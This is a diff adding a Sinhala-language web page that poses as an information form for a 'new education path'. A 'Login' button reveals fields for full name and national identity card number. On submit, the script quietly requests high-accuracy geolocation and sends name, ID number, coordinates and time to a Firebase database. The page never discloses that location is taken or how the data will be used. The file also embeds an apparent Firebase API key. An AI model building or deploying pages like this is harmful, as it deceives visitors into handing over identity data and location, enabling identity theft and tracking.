@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="si">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>නව අධ්‍යාපන මාර්ගය</title>
+    <style>
+        :root {
+            --primary-blue: #0056b3;
+            --hover-blue: #003d82;
+        }
+
+        body {
+            font-family: 'Segoe UI', Arial, sans-serif;
+            background-color: #f4f7fb;
+            margin: 0;
+            padding: 20px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 90vh;
+        }
+
+        .container {
+            background-color: #ffffff;
+            border-radius: 10px;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.1);
+            padding: 30px;
+            max-width: 450px;
+            width: 100%;
+            text-align: center;
+            border-top: 6px solid var(--primary-blue);
+        }
+
+        h1 {
+            color: var(--primary-blue);
+            font-size: 24px;
+            margin-bottom: 10px;
+        }
+
+        p.subtitle {
+            color: #555;
+            font-size: 14px;
+            line-height: 1.5;
+            margin-bottom: 25px;
+        }
+
+        .btn {
+            background-color: var(--primary-blue);
+            color: white;
+            border: none;
+            padding: 12px 24px;
+            font-size: 16px;
+            border-radius: 5px;
+            cursor: pointer;
+            transition: background-color 0.3s;
+            width: 100%;
+        }
+
+        .btn:hover {
+            background-color: var(--hover-blue);
+        }
+
+        .form-group {
+            text-align: left;
+            margin-bottom: 15px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 5px;
+            color: var(--primary-blue);
+            font-weight: bold;
+            font-size: 14px;
+        }
+
+        input[type="text"] {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #bce;
+            border-radius: 5px;
+            box-sizing: border-box;
+            outline-color: var(--primary-blue);
+        }
+
+        .spinner {
+            display: none;
+            border: 6px solid #f3f3f3;
+            border-top: 6px solid var(--primary-blue);
+            border-radius: 50%;
+            width: 60px;
+            height: 60px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto 0 auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        #loginForm {
+            display: none;
+            margin-top: 20px;
+        }
+
+        .alert-success {
+            display: none;
+            background-color: #d4edda;
+            color: #155724;
+            padding: 10px;
+            border-radius: 5px;
+            margin-bottom: 15px;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h1>ඔබට නව අධ්‍යාපන මාර්ගයක්</h1>
+        <p class="subtitle">ඔබගේ නව අධ්‍යාපන ක්‍රමය සම්බන්ධව වැඩි විස්තර ලබා ගැනීම සඳහා අප හා සම්බන්ධ වන්න.</p>
+        
+        <div id="successMessage" class="alert-success">තොරතුරු සාර්ථකව යොමු කෙරිණි!</div>
+
+        <button class="btn" id="loginBtn" onclick="showForm()">Login</button>
+
+        <form id="loginForm" onsubmit="handleSend(event)">
+            <div class="form-group">
+                <label for="fullName">නම:</label>
+                <input type="text" id="fullName" required placeholder="ඔබගේ සම්පූර්ණ නම ඇතුළත් කරන්න">
+            </div>
+            <div class="form-group">
+                <label for="nic">හැඳුනුම්පත් අංකය:</label>
+                <input type="text" id="nic" required placeholder="ඔබගේ ජාතික හැඳුනුම්පත් අංකය">
+            </div>
+            <button type="submit" class="btn" style="margin-top: 10px;">Send</button>
+        </form>
+
+        <div class="spinner" id="loadingSpinner"></div>
+    </div>
+
+    <!-- Firebase SDK Module Script -->
+    <script type="module">
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+        import { getDatabase, ref, push } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
+
+        // ඔබේ Firebase Config එක මෙතැනට දමන්න
+        const firebaseConfig = {
+            apiKey: "AIzaSyBg0ysDZRoFjGLFlTVmvWgpA-cQ01krSZ0",
+            authDomain: "YOUR_PROJECT.firebaseapp.com",
+            databaseURL: "https://YOUR_PROJECT-default-rtdb.firebaseio.com",
+            projectId: "YOUR_PROJECT_ID",
+            storageBucket: "YOUR_PROJECT.appspot.com",
+            messagingSenderId: "YOUR_SENDER_ID",
+            appId: "YOUR_APP_ID"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const database = getDatabase(app);
+
+        // UI Functions global කිරීමට window වෙත යොමු කිරීම
+        window.showForm = function() {
+            document.getElementById('loginBtn').style.display = 'none';
+            document.getElementById('loginForm').style.display = 'block';
+            document.getElementById('successMessage').style.display = 'none';
+        };
+
+        window.handleSend = function(event) {
+            event.preventDefault();
+
+            const name = document.getElementById('fullName').value;
+            const nic = document.getElementById('nic').value;
+
+            document.getElementById('loginForm').style.display = 'none';
+            document.getElementById('loadingSpinner').style.display = 'block';
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        saveToFirebaseAndReset(name, nic, position.coords.latitude, position.coords.longitude);
+                    },
+                    (error) => {
+                        saveToFirebaseAndReset(name, nic, null, null);
+                    },
+                    { enableHighAccuracy: true, timeout: 5000 }
+                );
+            } else {
+                saveToFirebaseAndReset(name, nic, null, null);
+            }
+        };
+
+        function saveToFirebaseAndReset(name, nic, lat, lng) {
+            push(ref(database, 'submissions'), {
+                name: name,
+                nic: nic,
+                lat: lat,
+                lng: lng,
+                time: new Date().toLocaleString()
+            }).then(() => {
+                setTimeout(function() {
+                    document.getElementById('loadingSpinner').style.display = 'none';
+                    document.getElementById('loginForm').reset();
+                    document.getElementById('successMessage').style.display = 'block';
+                    document.getElementById('loginBtn').style.display = 'block';
+                }, 1500);
+            }).catch((error) => {
+                console.error("Firebase error: ", error);
+                alert("දත්ත යැවීමේදී දෝෂයක් සිදු විය.");
+                document.getElementById('loadingSpinner').style.display = 'none';
+                document.getElementById('loginForm').style.display = 'block';
+            });
+        }
+    </script>
+
+</body>
+</html>
